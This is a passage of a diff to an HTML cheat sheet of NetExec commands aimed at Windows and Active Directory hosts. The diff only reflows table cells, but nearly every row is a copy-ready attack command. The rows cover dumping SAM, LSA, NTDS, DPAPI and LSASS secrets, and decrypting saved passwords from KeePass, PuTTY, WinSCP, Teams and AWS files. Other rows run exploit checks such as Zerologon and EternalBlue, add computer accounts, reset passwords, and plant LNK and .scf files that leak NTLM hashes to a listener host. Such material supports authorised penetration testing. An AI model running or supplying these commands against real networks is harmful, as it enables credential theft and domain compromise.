-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --sccm</td><td class="desc">Dump SCCM credentials (WMI)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass --sccm disk</td><td class="desc">Dump SCCM credentials (disk)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --sam</td><td class="desc">Dump SAM database</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --sam secdump</td><td class="desc">Dump SAM via secdump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --lsa</td><td class="desc">Dump LSA secrets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --lsa secdump</td><td class="desc">Dump LSA via secdump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb dc01.domain.local</td><td class="cmd">-u admin -p pass --ntds</td><td class="desc">Dump NTDS (DCSync via drsuapi)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb dc01.domain.local</td><td class="cmd">-u admin -p pass --ntds vss</td><td class="desc">Dump NTDS via VSS shadow copy</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb dc01.domain.local</td><td class="cmd">-u admin -p pass --ntds --user Administrator</td><td class="desc">Dump NTDS for specific user (safe on 2019)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb dc01.domain.local</td><td class="cmd">-u admin -p pass --ntds --enabled</td><td class="desc">Dump NTDS — enabled accounts only</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --dpapi</td><td class="desc">Dump DPAPI secrets</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --dpapi cookies</td><td class="desc">Dump DPAPI including browser cookies</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --dpapi nosystem</td><td class="desc">Dump DPAPI excluding SYSTEM blobs</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --dpapi --mkfile masterkeys.txt</td><td class="desc">DPAPI with external masterkey file</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --dpapi --pvk backupkey.pvk</td><td class="desc">DPAPI with domain backup key</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --sccm</td><td class="desc">Dump SCCM credentials (WMI)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass --sccm disk</td><td class="desc">Dump SCCM credentials (disk)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — Enumeration (Low Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M spider_plus</td><td class="desc">Recursively spider all shares, save JSON metadata</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M spider_plus -o READ_ONLY=false</td><td class="desc">Spider and download all files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M spider_plus -o DOWNLOAD_FLAG=True</td><td class="desc">Spider and download all accessible files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M enum_av</td><td class="desc">Enumerate AV/EDR products installed</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M enum_ca</td><td class="desc">Enumerate ADCS Certificate Authorities</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M spooler</td><td class="desc">Check if Print Spooler service is running</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M webdav</td><td class="desc">Check if WebClient (WebDAV) service is running</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M ioxidresolver</td><td class="desc">Discover additional network interfaces via IOXIDResolver</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M gpp_password</td><td class="desc">Find and decrypt GPP passwords (SYSVOL)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M gpp_autologin</td><td class="desc">Find GPP autologin credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M presence</td><td class="desc">Check for signs of broken tier infrastructure</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M gpo_deployed_privs</td><td class="desc">Enumerate GPO-deployed privilege assignments</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M spider_plus</td><td class="desc">Recursively spider all shares, save JSON metadata</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M spider_plus -o READ_ONLY=false</td><td class="desc">Spider and download all files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M spider_plus -o DOWNLOAD_FLAG=True</td><td class="desc">Spider and download all accessible files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M enum_av</td><td class="desc">Enumerate AV/EDR products installed</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M enum_ca</td><td class="desc">Enumerate ADCS Certificate Authorities</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M spooler</td><td class="desc">Check if Print Spooler service is running</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M webdav</td><td class="desc">Check if WebClient (WebDAV) service is running</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M ioxidresolver</td><td class="desc">Discover additional network interfaces via IOXIDResolver</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M gpp_password</td><td class="desc">Find and decrypt GPP passwords (SYSVOL)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M gpp_autologin</td><td class="desc">Find GPP autologin credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M presence</td><td class="desc">Check for signs of broken tier infrastructure</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M gpo_deployed_privs</td><td class="desc">Enumerate GPO-deployed privilege assignments</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — Vulnerability Checks (Low Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M ms17-010</td><td class="desc">EternalBlue (MS17-010)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M zerologon</td><td class="desc">Zerologon (CVE-2020-1472)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M nopac</td><td class="desc">NoPac (CVE-2021-42278/42287)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M printnightmare</td><td class="desc">PrintNightmare check</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M smbghost</td><td class="desc">SMBGhost (CVE-2020-0796)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M remove-mic</td><td class="desc">Drop the MIC (CVE-2019-1040)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M timeroast</td><td class="desc">Timeroasting — roast computer accounts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M coerce_plus -o LISTENER=10.10.10.99</td><td class="desc">Check coercion vulns (PetitPotam, PrinterBug, etc.)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M petitpotam</td><td class="desc">PetitPotam check</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M ms17-010</td><td class="desc">EternalBlue (MS17-010)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M zerologon</td><td class="desc">Zerologon (CVE-2020-1472)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M nopac</td><td class="desc">NoPac (CVE-2021-42278/42287)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M printnightmare</td><td class="desc">PrintNightmare check</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M smbghost</td><td class="desc">SMBGhost (CVE-2020-0796)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M remove-mic</td><td class="desc">Drop the MIC (CVE-2019-1040)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M timeroast</td><td class="desc">Timeroasting — roast computer accounts</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M coerce_plus -o LISTENER=10.10.10.99</td><td class="desc">Check coercion vulns (PetitPotam, PrinterBug, etc.)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M petitpotam</td><td class="desc">PetitPotam check</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — Privilege Escalation &amp; Execution (Low Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M add-computer -o NAME=EVILPC PASS='P@ss1'</td><td class="desc">Add/delete domain computer account</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M backup_operator</td><td class="desc">Exploit Backup Operator membership to dump NTDS</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M change-password -o USER=target NEWPASS='NewP@ss'</td><td class="desc">Change or reset a user password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M add-computer -o NAME=EVILPC PASS='P@ss1'</td><td class="desc">Add/delete domain computer account</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M backup_operator</td><td class="desc">Exploit Backup Operator membership to dump NTDS</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M change-password -o USER=target NEWPASS='NewP@ss'</td><td class="desc">Change or reset a user password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — NTLM Hash Capture (Low Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M slinky -o SERVER=10.10.10.99 NAME=test</td><td class="desc">Drop LNK backdoors in writable shares to capture hashes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M scuffy -o SERVER=10.10.10.99 NAME=test</td><td class="desc">Drop .scf files in writable shares</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M drop-sc -o URL=\\10.10.10.99\share</td><td class="desc">Drop .searchConnector-ms files for hash capture</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u user -p pass -M drop-library-ms -o URL=\\10.10.10.99\share</td><td class="desc">Drop .library-ms files (CVE-2025-24054) for NTLMv2 capture</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M slinky -o SERVER=10.10.10.99 NAME=test</td><td class="desc">Drop LNK backdoors in writable shares to capture hashes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M scuffy -o SERVER=10.10.10.99 NAME=test</td><td class="desc">Drop .scf files in writable shares</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M drop-sc -o URL=\\10.10.10.99\share</td><td class="desc">Drop .searchConnector-ms files for hash capture</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u user -p pass -M drop-library-ms -o URL=\\10.10.10.99\share</td><td class="desc">Drop .library-ms files (CVE-2025-24054) for NTLMv2 capture</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — Credential Dumping (High Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M lsassy</td><td class="desc">Dump LSASS credentials (lsassy)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M nanodump</td><td class="desc">Dump LSASS via nanodump (BYOVD)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M procdump</td><td class="desc">Dump LSASS via procdump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M handlekatz</td><td class="desc">Dump LSASS via handle duplication</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M mimikatz</td><td class="desc">Run Mimikatz sekurlsa::logonpasswords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M mimikatz -o COMMAND='privilege::debug'</td><td class="desc">Mimikatz with custom command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M hash_spider</td><td class="desc">Recursive LSASS dump using BH to find local admins</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M dpapi_hash</td><td class="desc">Extract DPAPI masterkey hashes for cracking</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M ntdsutil</td><td class="desc">Dump NTDS via ntdsutil (safer on 2019)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M msol</td><td class="desc">Extract Azure AD Connect (MSOL) sync credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M veeam</td><td class="desc">Extract Veeam backup credentials from SQL DB</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M lsassy</td><td class="desc">Dump LSASS credentials (lsassy)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M nanodump</td><td class="desc">Dump LSASS via nanodump (BYOVD)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M procdump</td><td class="desc">Dump LSASS via procdump</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M handlekatz</td><td class="desc">Dump LSASS via handle duplication</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M mimikatz</td><td class="desc">Run Mimikatz sekurlsa::logonpasswords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M mimikatz -o COMMAND='privilege::debug'</td><td class="desc">Mimikatz with custom command</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M hash_spider</td><td class="desc">Recursive LSASS dump using BH to find local admins</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M dpapi_hash</td><td class="desc">Extract DPAPI masterkey hashes for cracking</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M ntdsutil</td><td class="desc">Dump NTDS via ntdsutil (safer on 2019)</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M msol</td><td class="desc">Extract Azure AD Connect (MSOL) sync credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M veeam</td><td class="desc">Extract Veeam backup credentials from SQL DB</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
 </table>
 
 <h2>SMB Modules — Application Credentials (High Priv)</h2>
 <table>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M keepass_discover</td><td class="desc">Find KeePass database files and processes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M keepass_trigger -o KEEPASS_CONFIG_PATH='C:\...'</td><td class="desc">KeePass export trigger to dump master password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M mobaxterm</td><td class="desc">Decrypt MobaXterm saved credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M mremoteng</td><td class="desc">Decrypt mRemoteNG saved credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M putty</td><td class="desc">Extract PuTTY saved sessions and keys</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M rdcman</td><td class="desc">Decrypt Remote Desktop Connection Manager creds</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M winscp</td><td class="desc">Extract WinSCP saved passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M vnc</td><td class="desc">Extract VNC saved passwords from registry</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M wifi</td><td class="desc">Extract saved WiFi passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M teams_localdb</td><td class="desc">Extract Microsoft Teams SSO auth cookie</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M wam</td><td class="desc">Extract Windows Authentication Manager (WAM) tokens</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M iis</td><td class="desc">Find IIS application pool credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M powershell_history</td><td class="desc">Retrieve PowerShell history files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M eventlog_creds</td><td class="desc">Search Windows event logs for credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M aws_credentials</td><td class="desc">Find AWS credential files on target</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M notepad++</td><td class="desc">Retrieve unsaved Notepad++ buffer files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M recent_files</td><td class="desc">List recently accessed files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
-  <tr><td class="label">nxc smb 192.168.1.10 -u admin -p pass -M snipped</td><td class="desc">Retrieve Snipping Tool temporary files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M keepass_discover</td><td class="desc">Find KeePass database files and processes</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M keepass_trigger -o KEEPASS_CONFIG_PATH='C:\...'</td><td class="desc">KeePass export trigger to dump master password</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M mobaxterm</td><td class="desc">Decrypt MobaXterm saved credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M mremoteng</td><td class="desc">Decrypt mRemoteNG saved credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M putty</td><td class="desc">Extract PuTTY saved sessions and keys</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M rdcman</td><td class="desc">Decrypt Remote Desktop Connection Manager creds</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M winscp</td><td class="desc">Extract WinSCP saved passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M vnc</td><td class="desc">Extract VNC saved passwords from registry</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M wifi</td><td class="desc">Extract saved WiFi passwords</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M teams_localdb</td><td class="desc">Extract Microsoft Teams SSO auth cookie</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M wam</td><td class="desc">Extract Windows Authentication Manager (WAM) tokens</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M iis</td><td class="desc">Find IIS application pool credentials</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
+  <tr><td class="label">nxc smb 192.168.1.10</td><td class="cmd">-u admin -p pass -M powershell_history</td><td class="desc">Retrieve PowerShell history files</td><td class="copy-cell"><button class="copy-btn" onclick="copyRow(this)">copy</button></td></tr>
